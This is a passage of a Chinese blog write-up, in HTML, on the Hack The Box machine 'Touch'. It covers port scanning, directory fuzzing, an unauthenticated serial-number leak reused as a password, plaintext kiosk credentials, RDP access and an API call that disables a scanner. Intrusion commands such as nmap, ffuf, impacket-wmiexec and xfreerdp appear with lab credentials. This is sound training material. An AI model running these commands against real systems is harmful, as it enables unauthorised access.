@@ -1,0 +1,827 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权 | Hello World</title><meta name="author" content="忆念"><meta name="copyright" content="忆念"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="0. 攻击链全貌123456789101112131415161718192021135&#x2F;tcp   msrpc139&#x2F;tcp   filtered                          ← 445 也被过滤，wmiexec&#x2F;smbexec 全废445&#x2F;tcp   filtered3389&#x2F;tcp  ms-wbt-server       ← 唯一可行的落脚点5985&#x2F;tcp  wsm">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权">
+<meta property="og:url" content="https://luaihua.github.io/2026/12/05/HTB-Touch-DeviceHub%E5%BA%8F%E5%88%97%E5%8F%B7%E6%B3%84%E9%9C%B2%E5%88%B0Kiosk%E9%80%83%E9%80%B8%E4%B8%8EMySQL-UDF%E6%8F%90%E6%9D%83/index.html">
+<meta property="og:site_name" content="Hello World">
+<meta property="og:description" content="0. 攻击链全貌123456789101112131415161718192021135&#x2F;tcp   msrpc139&#x2F;tcp   filtered                          ← 445 也被过滤，wmiexec&#x2F;smbexec 全废445&#x2F;tcp   filtered3389&#x2F;tcp  ms-wbt-server       ← 唯一可行的落脚点5985&#x2F;tcp  wsm">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://luaihua.github.io/images/tx6.png">
+<meta property="article:published_time" content="2026-12-05T07:30:00.000Z">
+<meta property="article:modified_time" content="2026-12-05T09:51:51.945Z">
+<meta property="article:author" content="忆念">
+<meta property="article:tag" content="HTB">
+<meta property="article:tag" content="MySQL">
+<meta property="article:tag" content="UDF">
+<meta property="article:tag" content="Windows">
+<meta property="article:tag" content="kiosk">
+<meta property="article:tag" content="提权">
+<meta property="article:tag" content="渗透测试">
+<meta property="article:tag" content="设备管理">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://luaihua.github.io/images/tx6.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权",
+  "url": "https://luaihua.github.io/2026/12/05/HTB-Touch-DeviceHub%E5%BA%8F%E5%88%97%E5%8F%B7%E6%B3%84%E9%9C%B2%E5%88%B0Kiosk%E9%80%83%E9%80%B8%E4%B8%8EMySQL-UDF%E6%8F%90%E6%9D%83/",
+  "image": "https://luaihua.github.io/images/tx6.png",
+  "datePublished": "2026-12-05T07:30:00.000Z",
+  "dateModified": "2026-12-05T09:51:51.945Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "忆念",
+      "url": "https://luaihua.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/images/bj.webp"><link rel="canonical" href="https://luaihua.github.io/2026/12/05/HTB-Touch-DeviceHub%E5%BA%8F%E5%88%97%E5%8F%B7%E6%B3%84%E9%9C%B2%E5%88%B0Kiosk%E9%80%83%E9%80%B8%E4%B8%8EMySQL-UDF%E6%8F%90%E6%9D%83/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.5.4"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.1.0/css/all.min.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/ui@6.1.9/dist/fancybox/fancybox.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":true,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'fancybox',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style>:root{--hl-bg:#000;--hltools-bg:#111;--hlnumber-bg:#000}figure.highlight table::-webkit-scrollbar-thumb,.container figure.highlight.default pre::-webkit-scrollbar-thumb{background:rgba(255,255,255,0.6)!important}@-moz-document url-prefix(){figure.highlight{scrollbar-color:rgba(255,255,255,0.6) transparent}}body{cursor:url("/img/diamond-sword-cursor.png") 0 0, auto}a,button,.site-page,.article-title,.article-meta__tags,[role=button],input,select,summary{cursor:url("/img/diamond-sword-cursor.png") 0 0, pointer}table, table th, table td{border-color:#000!important}[data-theme=dark] table,[data-theme=dark] table th,[data-theme=dark] table td{border-color:#333!important}</style><style>.article-meta-wrap .article-meta__tags{display:inline-block;padding:0 10px;border:1px solid #49b1f5;border-radius:10px;color:#49b1f5!important;font-size:.85em;transition:all .2s ease}.article-meta-wrap .article-meta__tags:hover{background:#49b1f5;color:#fff!important;text-decoration:none!important} #recent-posts .recent-post-item,#aside-content .card-widget,.layout .pagination>*:not(.space),#post{background:rgba(255,255,255,0.55)!important;-webkit-backdrop-filter:blur(5px);backdrop-filter:blur(5px)}[data-theme=dark] #recent-posts .recent-post-item,[data-theme=dark] #aside-content .card-widget,[data-theme=dark] .layout .pagination>*:not(.space),[data-theme=dark] #post{background:rgba(0,0,0,0.35)!important;-webkit-backdrop-filter:blur(5px);backdrop-filter:blur(5px)} #footer{background:rgba(0,0,0,0.3)!important;-webkit-backdrop-filter:blur(8px);backdrop-filter:blur(8px);border-top:1px solid rgba(73,177,245,0.2)!important;padding:20px 0!important}#footer::before{display:none!important}#footer .footer-other{text-align:center;opacity:.9}#footer .footer-other .footer-copyright{font-size:.9em;margin-bottom:6px}#footer .footer-other .footer_custom_text{font-size:.85em;color:var(--text-light)}#footer a{color:#49b1f5!important;transition:all .3s}#footer a:hover{color:#ff7242!important;text-shadow:0 0 8px rgba(73,177,245,0.5)}#footer .footer-separator{margin:0 8px;opacity:.4} </style><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/images/bj6.png);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/images/tx6.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">44</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">41</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header" style="background-image: url(/images/bj3.jpg);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/images/bj.webp" alt="Logo" loading='lazy'><span class="site-name">Hello World</span></a><a class="nav-page-title" href="/"><span class="site-name">HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-05T07:30:00.000Z" title="发表于 2026-12-05 15:30:00">2026-12-05</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-05T09:51:51.945Z" title="更新于 2026-12-05 17:51:51">2026-12-05</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">9k</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>34分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2 id="0-攻击链全貌"><a href="#0-攻击链全貌" class="headerlink" title="0. 攻击链全貌"></a>0. 攻击链全貌</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line">135/tcp   msrpc</span><br><span class="line">139/tcp   filtered                          ← 445 也被过滤，wmiexec/smbexec 全废</span><br><span class="line">445/tcp   filtered</span><br><span class="line">3389/tcp  ms-wbt-server       ← 唯一可行的落脚点</span><br><span class="line">5985/tcp  wsman               ← 凭据对但 KioskUser 无权限</span><br><span class="line">8443/tcp  Microsoft-HTTPAPI   ← Nexion DeviceHub（明文 HTTP！）</span><br><span class="line">   └─ GET /api/status 无鉴权</span><br><span class="line">        └─ 泄露序列号 NX-DH-2024-B7042</span><br><span class="line">              └─ 序列号就是登录密码 → /dashboard</span><br><span class="line">                    └─ 页面明文展示 KioskUser : K!0sk2026#</span><br><span class="line">                          └─ RDP 登录 kiosk（WinRM 拒绝）</span><br><span class="line">                                └─ /api/scanner/power 关闭扫描仪</span><br><span class="line">                                      └─ kiosk 点 SCAN BADGE → 异常弹窗</span><br><span class="line">                                            └─ 弹窗里的支持链接 → Edge</span><br><span class="line">                                                  └─ Ctrl+O 原生文件对话框</span><br><span class="line">                                                        └─ 打开 cmd.exe   ← user.txt</span><br><span class="line">                                                              └─ 枚举</span><br><span class="line">                                                                    └─ C:\ProgramData\HTB Airways\refresh-dates.bat</span><br><span class="line">                                                                          └─ 明文 MySQL root 密码</span><br><span class="line">                                                                                └─ plugin_dir 可写 + mysqld 是 LocalSystem</span><br><span class="line">                                                                                      └─ UDF: sys_eval → SYSTEM   ← root.txt</span><br></pre></td></tr></table></figure>
+
+<p>这台机器（HTB Season 12 &#x2F; Windows 11 Build 26100 &#x2F; 主机名 <code>KIOSK-042</code>）的设计思路很典型：<strong>把一个「设备管理面」和一个「物理机 kiosk」拼在一起，让你用前者的控制权去破坏后者的正常业务流程，从而逼出错误处理路径。</strong> 全程没有内存漏洞、没有 0day，全是配置错误 + 逻辑缺陷的串联。</p>
+<hr>
+<h2 id="1-信息收集"><a href="#1-信息收集" class="headerlink" title="1. 信息收集"></a>1. 信息收集</h2><h3 id="1-1-端口扫描"><a href="#1-1-端口扫描" class="headerlink" title="1.1 端口扫描"></a>1.1 端口扫描</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sC -sV -p- --min-rate 2000 10.129.223.240 -oN allports.txt</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">PORT     STATE    SERVICE       VERSION</span><br><span class="line">135/tcp  open     msrpc         Microsoft Windows RPC</span><br><span class="line">139/tcp  filtered netbios-ssn</span><br><span class="line">445/tcp  filtered microsoft-ds</span><br><span class="line">3389/tcp open     ms-wbt-server Microsoft Terminal Service</span><br><span class="line">5985/tcp  open     wsman         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span><br><span class="line">8443/tcp open     http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span><br><span class="line">|_http-server-header: Microsoft-HTTPAPI/2.0</span><br><span class="line">|_http-cors: GET POST PUT OPTIONS</span><br><span class="line">| http-title: Nexion DeviceHub - Login</span><br><span class="line">|_Requested resource was /login</span><br><span class="line">Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows</span><br></pre></td></tr></table></figure>
+
+<p>一开始有两件事值得记下来：</p>
+<ol>
+<li><p><strong>139&#x2F;445 是 filtered，不是 closed。</strong> 这意味着 <code>impacket-wmiexec</code> &#x2F; <code>smbexec</code> &#x2F; <code>psexec</code> &#x2F; <code>smbclient -L</code> 全部走不通——它们要么用 445 回连共享来拉输出，要么直接用 SMB 传 payload。135 虽然开着（DCOM 通），但没有 445 就只是半条命：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">impacket-wmiexec <span class="string">&#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27;</span> <span class="string">&quot;whoami&quot;</span></span><br><span class="line"><span class="comment"># → 空输出，卡到超时</span></span><br><span class="line">smbclient -L //10.129.223.240 -U <span class="string">&quot;KIOSK-042\\KioskUser%K!0sk2026#&quot;</span></span><br><span class="line"><span class="comment"># → do_connect: Connection to 10.129.223.240 failed (Error NT_STATUS_IO_TIMEOUT)</span></span><br></pre></td></tr></table></figure>
+
+<p>这个判断很重要，<strong>它直接告诉你后面只能走 RDP</strong>，不用在 WinRM&#x2F;SMB 上浪费时间。</p>
+</li>
+<li><p><strong>8443 是明文 HTTP，不是 HTTPS。</strong> 端口号 8443 的惯性思维是”HTTPS”，但 nmap 把它识别成 <code>http</code> 而不是 <code>https-alt</code>。直接 <code>curl https://...:8443</code> 会报：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl: (35) error:0A00010B:SSL routines::wrong version number</span><br></pre></td></tr></table></figure>
+
+<p>改成 <code>curl http://10.129.223.240:8443</code> 立刻就通了。<strong>看到 8443&#x2F;9443 先用 <code>curl -v http://</code> 试一次</strong>，能省不少时间。</p>
+</li>
+</ol>
+<hr>
+<h2 id="2-Web-枚举（8443）"><a href="#2-Web-枚举（8443）" class="headerlink" title="2. Web 枚举（8443）"></a>2. Web 枚举（8443）</h2><h3 id="2-1-目录爆破"><a href="#2-1-目录爆破" class="headerlink" title="2.1 目录爆破"></a>2.1 目录爆破</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ffuf -u http://10.129.223.240:8443/FUZZ -w /usr/share/wordlists/dirb/common.txt -<span class="built_in">fc</span> 302</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">api          [Status: 403, Size: 35]</span><br><span class="line">favicon.ico  [Status: 200, Size: 452]</span><br><span class="line">login        [Status: 200, Size: 3572]</span><br></pre></td></tr></table></figure>
+
+<p><code>/api</code> 返回 <strong>403 而不是 404</strong>，说明目录真实存在、只是需要更具体的子路径。下钻一层：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ffuf -u http://10.129.223.240:8443/api/FUZZ -w /usr/share/wordlists/dirb/common.txt -<span class="built_in">fc</span> 302</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">scan    [Status: 405, Size: 30]   ← 方法不对，是 POST 端点</span><br><span class="line">status  [Status: 200, Size: 116]  ← 无鉴权直出数据</span><br></pre></td></tr></table></figure>
+
+<h3 id="2-2-api-status：未授权信息泄露"><a href="#2-2-api-status：未授权信息泄露" class="headerlink" title="2.2 &#x2F;api&#x2F;status：未授权信息泄露"></a>2.2 &#x2F;api&#x2F;status：未授权信息泄露</h3><p>浏览器直接访问 <code>/api/status</code>，返回设备型号、序列号、固件版本与在线状态：</p>
+<p><img src="/images/HTB-Touch-01-api-status.png" alt="浏览器直接访问 &#x2F;api&#x2F;status，未登录即返回设备型号、序列号、固件版本与在线状态（重开靶机后ip变为 10.129.226.54）" loading='lazy'></p>
+<p>这是整台机器的<strong>第一个核心缺陷</strong>：一个不需要任何凭据的接口，把设备序列号公之于众。</p>
+<p>而 <code>uptime</code> 这个字段后面会变成情报——它是秒数，涨到某个值机器会被重置，重打时要重新取序列号。</p>
+<h3 id="2-3-序列号就是密码"><a href="#2-3-序列号就是密码" class="headerlink" title="2.3 序列号就是密码"></a>2.3 序列号就是密码</h3><p>访问 <code>/login</code> 是一个只有一个输入框的”设备密码”页面。</p>
+<p><img src="/images/HTB-Touch-02-login.png" alt="DeviceHub 登录页：全页只有一个 Device password 输入框，没有任何用户名概念" loading='lazy'></p>
+<p>把序列号填进去</p>
+<p><strong>这是典型的两类错误叠加：</strong></p>
+<ol>
+<li><strong>把标识符当秘密</strong>（serial-as-password）。序列号是设备铭牌上印着的、售后要报的、库存系统里存的东西，它的设计目标就是”可公开”，拿它当认证因子等于没有认证。</li>
+<li><strong>泄露接口无鉴权</strong>。就算序列号真的保密，<code>/api/status</code> 又把它送出来了。</li>
+</ol>
+<h3 id="2-4-Dashboard-泄露-KioskUser-凭据"><a href="#2-4-Dashboard-泄露-KioskUser-凭据" class="headerlink" title="2.4 Dashboard 泄露 KioskUser 凭据"></a>2.4 Dashboard 泄露 KioskUser 凭据</h3><p>登录后的 dashboard 列出两台被管设备：</p>
+<ul>
+<li>Passport Scanner（序列号 <code>NX-SR-2024-0042</code>）</li>
+<li>Boarding Pass Printer（序列号 <code>NX-TP-2024-0042</code>）</li>
+</ul>
+<p>每台设备的详情卡片里都带一行”关联操作员账户”，而且是<strong>明文</strong>，只有一个小 <code>hide</code> 按钮做障眼法：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">KioskUser : K!0sk2026#</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/HTB-Touch-03-dashboard-creds.png" alt="Scanner 页的 Device Information 卡片：Status 已 OFFLINE，下方 Username &#x2F; Password 两行直接明文列出 KioskUser 与 K!0sk2026#" loading='lazy'></p>
+<p><strong>第二个核心缺陷</strong>：管理面板把 kiosk 本地账户的明文密码展示给了任何拿到设备密码的人。而且注意这个密码本身——<code>K!0sk2026#</code> 是典型的”满足复杂度策略但语义可猜”的密码（Kiosk + 年份 + 符号），如果拿不到 dashboard，说不定字典也能撞出来。</p>
+<hr>
+<h2 id="3-凭据验证：WinRM-拒绝，RDP-可用"><a href="#3-凭据验证：WinRM-拒绝，RDP-可用" class="headerlink" title="3. 凭据验证：WinRM 拒绝，RDP 可用"></a>3. 凭据验证：WinRM 拒绝，RDP 可用</h2><p>拿到 <code>KioskUser:K!0sk2026#</code> 后，因为 5985&#x2F;3389 都开着，先做凭据复用测试：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nxc winrm 10.129.223.240 -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">WINRM  10.129.223.240  5985  KIOSK-042  [*] Windows 11 / Server 2025 Build 26100 (name:KIOSK-042) (domain:KIOSK-042)</span><br><span class="line">WINRM  10.129.223.240  5985  KIOSK-042  [-] KIOSK-042\KioskUser:K!0sk2026#</span><br></pre></td></tr></table></figure>
+
+<p>被拒。<strong>注意这里的判断逻辑</strong>：<code>[-]</code> 只代表”这个账户不能通过 WinRM 认证”，不代表密码错。WinRM 需要用户属于 <code>Remote Management Users</code> 或 <code>Administrators</code> 组，而 kiosk 账户显然不在。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nxc rdp 10.129.223.240 -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">RDP  10.129.223.240  3389  [*] Probably old, doesn&#x27;t support HYBRID or HYBRID_EX (nla:False)</span><br><span class="line">RDP  10.129.223.240  3389  [-] None\KioskUser:K!0sk2026# (Server refused our connection request! Reason: SSL_NOT_ALLOWED_BY_SERVER)</span><br></pre></td></tr></table></figure>
+
+<p>这个 <code>SSL_NOT_ALLOWED_BY_SERVER</code> <strong>也不是密码错误</strong>，是 NLA（Network Level Authentication）协商失败。靶机关掉了 NLA，只允许裸 RDP 安全层。</p>
+<p>答案很简单：客户端强制走裸 RDP 安全层就行（<code>/sec:rdp</code>，下一节给完整命令）。<strong>凭据本身完全有效，前面的失败全是协议层限制。</strong></p>
+<blockquote>
+<p><strong>教训</strong>：<code>nxc</code> 的 <code>[-]</code> 要结合具体报错解读。<code>STATUS_LOGON_FAILURE</code> 才是密码错；<code>SSL_NOT_ALLOWED_BY_SERVER</code>、<code>KDC_ERR_*</code>、<code>ACCESS_DENIED</code> 都是别的问题。</p>
+</blockquote>
+<hr>
+<h2 id="4-突破-Kiosk：从图形界面拿到-cmd"><a href="#4-突破-Kiosk：从图形界面拿到-cmd" class="headerlink" title="4. 突破 Kiosk：从图形界面拿到 cmd"></a>4. 突破 Kiosk：从图形界面拿到 cmd</h2><h3 id="4-1-从-RDP-进入-kiosk"><a href="#4-1-从-RDP-进入-kiosk" class="headerlink" title="4.1 从 RDP 进入 kiosk"></a>4.1 从 RDP 进入 kiosk</h3><p>用 xfreerdp 连上去（靶机关了 NLA，必须加 <code>/sec:rdp</code>）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">xfreerdp3 /v:10.129.223.240 /u:KioskUser /p:<span class="string">&#x27;K!0sk2026#&#x27;</span> /cert:ignore /sec:rdp</span><br></pre></td></tr></table></figure>
+
+<p>连上后是一个全屏 kiosk 应用——HTB Airways 值机终端。整页只有两个可点区域：中央的 <code>SELF CHECK-IN</code> 圆钮，和右下角的 <code>STAFF LOGIN</code>。没有地址栏、没有任务栏、没有开始菜单，<code>Alt+Tab</code> 也切不出别的窗口。</p>
+<p><img src="/images/HTB-Touch-05-kiosk-home.png" alt="kiosk 主页：SELF CHECK-IN 主入口 + 右下角 STAFF LOGIN，底部状态栏显示 Terminal 4 &#x2F; Gate B7 &#x2F; Kiosk #042 &#x2F; System Online" loading='lazy'></p>
+<h3 id="4-2-两条业务流都卡在”扫描”上"><a href="#4-2-两条业务流都卡在”扫描”上" class="headerlink" title="4.2 两条业务流都卡在”扫描”上"></a>4.2 两条业务流都卡在”扫描”上</h3><p>kiosk 提供两条路：</p>
+<ul>
+<li><strong>Self Check-in</strong>：第一步输姓名&#x2F;预订号能过，第二步要<strong>刷护照</strong>。</li>
+<li><strong>Staff Login</strong>：要<strong>刷员工工牌</strong>。</li>
+</ul>
+<p>两条路都需要物理扫描硬件，这是设计上的”防逃逸”：不给你任何自由输入的入口。</p>
+<h3 id="4-3-制造异常：关掉扫描仪"><a href="#4-3-制造异常：关掉扫描仪" class="headerlink" title="4.3 制造异常：关掉扫描仪"></a>4.3 制造异常：关掉扫描仪</h3><p>两条路都卡在”扫描”这一步。这时候回到 8443 的 dashboard——那里有设备的电源开关，点一下就能把扫描仪关掉（关掉之后 Scanner 页的 Status 会从绿色 ONLINE 变成红色 OFFLINE，右上角同步显示 <code>Scanner Offline</code>）。</p>
+<p>也可以直接用 API 关：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">curl -s -X POST http://10.129.223.240:8443/api/scanner/power \</span><br><span class="line">  -H <span class="string">&#x27;Content-Type: application/json&#x27;</span> \</span><br><span class="line">  -b <span class="string">&#x27;nxsession=988348d3155e41b895cf38d657545219&#x27;</span> \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;powered&quot;:false&#125;&#x27;</span></span><br></pre></td></tr></table></figure>
+
